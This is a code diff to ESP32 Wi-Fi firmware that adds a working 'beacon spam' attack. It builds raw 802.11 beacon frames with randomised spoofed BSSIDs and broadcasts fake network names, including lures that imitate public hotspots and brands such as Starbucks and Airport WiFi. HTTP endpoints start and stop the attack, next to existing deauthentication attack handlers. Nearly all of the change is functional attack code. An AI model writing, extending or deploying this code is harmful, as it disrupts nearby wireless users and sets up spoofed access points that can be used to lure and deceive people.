@@ -3867,6 +3867,131 @@ static esp_err_t cyber_deauth_stop_handler(httpd_req_t *req) {
     return send_result(req, true, NULL);
 }
 
+/* ================= Beacon Spam v1 (popup + clone) ================= */
+#define BEACON_MAX_SSIDS 32
+static char s_beacon_ssids[BEACON_MAX_SSIDS][33];
+static volatile int s_beacon_ssid_count = 0;
+static volatile bool s_beacon_on = false;
+static volatile int s_beacon_sent = 0;
+static volatile int s_beacon_last_err = 0;
+static uint16_t s_beacon_seq = 0;
+
+static int build_beacon_frame(uint8_t *buf, const uint8_t *bssid, const char *ssid) {
+    int pos = 0;
+    buf[pos++] = 0x80; buf[pos++] = 0x00;
+    buf[pos++] = 0x00; buf[pos++] = 0x00;
+    memset(buf+pos, 0xff, 6); pos += 6;
+    memcpy(buf+pos, bssid, 6); pos += 6;
+    memcpy(buf+pos, bssid, 6); pos += 6;
+    uint16_t seq = (s_beacon_seq & 0x0FFF) << 4;
+    buf[pos++] = seq & 0xff;
+    buf[pos++] = (seq >> 8) & 0xff;
+    s_beacon_seq++;
+    int64_t ts = esp_timer_get_time();
+    memcpy(buf+pos, &ts, 8); pos += 8;
+    buf[pos++] = 0x64; buf[pos++] = 0x00;
+    buf[pos++] = 0x11; buf[pos++] = 0x04;
+    int slen = (int)strlen(ssid);
+    if (slen > 32) slen = 32;
+    buf[pos++] = 0x00; buf[pos++] = (uint8_t)slen;
+    memcpy(buf+pos, ssid, slen); pos += slen;
+    static const uint8_t rates[8] = {0x82,0x84,0x8b,0x96,0x0c,0x12,0x18,0x24};
+    buf[pos++] = 0x01; buf[pos++] = 8;
+    memcpy(buf+pos, rates, 8); pos += 8;
+    buf[pos++] = 0x03; buf[pos++] = 0x01; buf[pos++] = 0x01;
+    buf[pos++] = 0x30; buf[pos++] = 0x12;
+    buf[pos++] = 0x01; buf[pos++] = 0x00;
+    buf[pos++] = 0x00; buf[pos++] = 0x0f; buf[pos++] = 0xac; buf[pos++] = 0x04;
+    buf[pos++] = 0x01; buf[pos++] = 0x00;
+    buf[pos++] = 0x00; buf[pos++] = 0x0f; buf[pos++] = 0xac; buf[pos++] = 0x04;
+    buf[pos++] = 0x01; buf[pos++] = 0x00;
+    buf[pos++] = 0x00; buf[pos++] = 0x0f; buf[pos++] = 0xac; buf[pos++] = 0x02;
+    return pos;
+}
+
+static const char *s_popup_ssids[] = {
+    "Free WiFi", "Public WiFi", "iPhone", "AndroidAP",
+    "Hotel WiFi", "Coffee Shop", "Guest Network",
+    "Starbucks", "McDonalds", "Airport WiFi",
+    "Samsung", "Huawei", "TP-Link", "D-Link",
+    "Home Network", "Linksys", "NETGEAR", "Belkin",
+    "HP-Print", "Printer", "Test AP"
+};
+#define POPUP_SSID_COUNT ((int)(sizeof(s_popup_ssids)/sizeof(s_popup_ssids[0])))
+
+static void beacon_task(void *arg) {
+    (void)arg;
+    uint8_t frame[128];
+    uint8_t bssid[6];
+    for (int i = 0; i < 6; i++) bssid[i] = (uint8_t)(esp_random() & 0xff);
+    bssid[0] = (uint8_t)((bssid[0] & 0xfe) | 0x02);
+    int idx = 0;
+    while (s_beacon_on) {
+        int n = s_beacon_ssid_count;
+        const char *ssid;
+        if (n > 0) ssid = s_beacon_ssids[idx % n];
+        else ssid = s_popup_ssids[idx % POPUP_SSID_COUNT];
+        idx++;
+        int len = build_beacon_frame(frame, bssid, ssid);
+        esp_err_t e = esp_wifi_80211_tx(WIFI_IF_STA, frame, (uint16_t)len, true);
+        if (e == ESP_OK) { s_beacon_sent++; s_beacon_last_err = 0; }
+        else { s_beacon_last_err = (int)e; }
+        if (idx % 4 == 0) {
+            for (int i = 0; i < 6; i++) bssid[i] = (uint8_t)(esp_random() & 0xff);
+            bssid[0] = (uint8_t)((bssid[0] & 0xfe) | 0x02);
+        }
+        vTaskDelay(pdMS_TO_TICKS(100));
+    }
+    s_beacon_on = false;
+    vTaskDelete(NULL);
+}
+
+static esp_err_t cyber_beacon_start_handler(httpd_req_t *req) {
+    if (!cyber_session_ok(req)) return require_session_api(req);
+    char buf[512];
+    read_body(req, buf, sizeof(buf));
+    cJSON *j = cJSON_Parse(buf);
+    if (!j) return send_result(req, false, "bad json");
+    cJSON *ssids = cJSON_GetObjectItem(j, "ssids");
+    s_beacon_ssid_count = 0;
+    if (cJSON_IsArray(ssids)) {
+        cJSON *ss = NULL;
+        cJSON_ArrayForEach(ss, ssids) {
+            if (s_beacon_ssid_count >= BEACON_MAX_SSIDS) break;
+            if (cJSON_IsString(ss) && ss->valuestring && ss->valuestring[0]) {
+                snprintf(s_beacon_ssids[s_beacon_ssid_count], 33, "%.32s", ss->valuestring);
+                s_beacon_ssid_count++;
+            }
+        }
+    }
+    cJSON_Delete(j);
+    if (s_beacon_on) return send_result(req, false, "already running");
+    s_beacon_sent = 0;
+    s_beacon_on = true;
+    if (xTaskCreate(beacon_task, "beacon", 3072, NULL, 4, NULL) != pdPASS) {
+        s_beacon_on = false;
+        return send_result(req, false, "task create failed");
+    }
+    return send_result(req, true, NULL);
+}
+
+static esp_err_t cyber_beacon_stop_handler(httpd_req_t *req) {
+    if (!cyber_session_ok(req)) return require_session_api(req);
+    s_beacon_on = false;
+    return send_result(req, true, NULL);
+}
+
+static esp_err_t cyber_beacon_status_handler(httpd_req_t *req) {
+    if (!cyber_session_ok(req)) return require_session_api(req);
+    cJSON *r = cJSON_CreateObject();
+    cJSON_AddBoolToObject(r, "running", s_beacon_on);
+    cJSON_AddNumberToObject(r, "sent", s_beacon_sent);
+    cJSON_AddNumberToObject(r, "err", s_beacon_last_err);
+    cJSON_AddNumberToObject(r, "ssid_count", s_beacon_ssid_count);
+    return send_json(req, r);
+}
+
+
 
 
 
@@ -4581,7 +4706,7 @@ static void start_webserver(void) {
     blocklist_load();
     { char ra[4]; get_setting("remote_admin", ra, sizeof(ra)); s_remote_admin_on = (ra[0] != '0'); }
     httpd_config_t config = HTTPD_DEFAULT_CONFIG();
-    config.max_uri_handlers = 48;
+    config.max_uri_handlers = 56;
     config.stack_size = 8192;
     config.open_fn = remote_gate_open;   /* remote_admin OFF: upstream IP wale connections yahin band */
     config.lru_purge_enable = true;   /* sockets bhar jayen to sab se purana idle socket band: admin page hang fix */
@@ -4626,6 +4751,9 @@ static void start_webserver(void) {
         {.uri = "/api/cyber/deauth/start", .method = HTTP_POST, .handler = cyber_deauth_start_handler},
         {.uri = "/api/cyber/deauth/stop",  .method = HTTP_POST, .handler = cyber_deauth_stop_handler},
         {.uri = "/api/cyber/deauth/status",.method = HTTP_GET,  .handler = cyber_deauth_status_handler},
+        {.uri = "/api/cyber/beacon/start", .method = HTTP_POST, .handler = cyber_beacon_start_handler},
+        {.uri = "/api/cyber/beacon/stop",  .method = HTTP_POST, .handler = cyber_beacon_stop_handler},
+        {.uri = "/api/cyber/beacon/status",.method = HTTP_GET,  .handler = cyber_beacon_status_handler},
         {.uri = "/api/scan/start",     .method = HTTP_POST, .handler = scan_start_post_handler},
         {.uri = "/api/scan",           .method = HTTP_GET,  .handler = scan_get_handler},
         {.uri = "/api/deauth",         .method = HTTP_GET,  .handler = deauth_get_handler},
